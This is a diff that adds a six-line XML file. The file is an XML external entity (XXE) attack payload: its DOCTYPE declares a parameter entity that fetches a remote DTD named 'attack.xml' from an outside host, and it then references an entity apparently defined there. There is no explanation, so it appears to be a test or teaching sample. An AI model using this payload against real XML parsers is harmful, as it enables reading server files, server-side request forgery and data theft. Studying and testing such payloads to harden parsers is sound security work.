@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE ANY[
+<!ENTITY % remote SYSTEM "http://pages.cs.wisc.edu/~yih/phpExample/attack.xml">
+    %remote;
+]>
+<root>&rrr;</root>
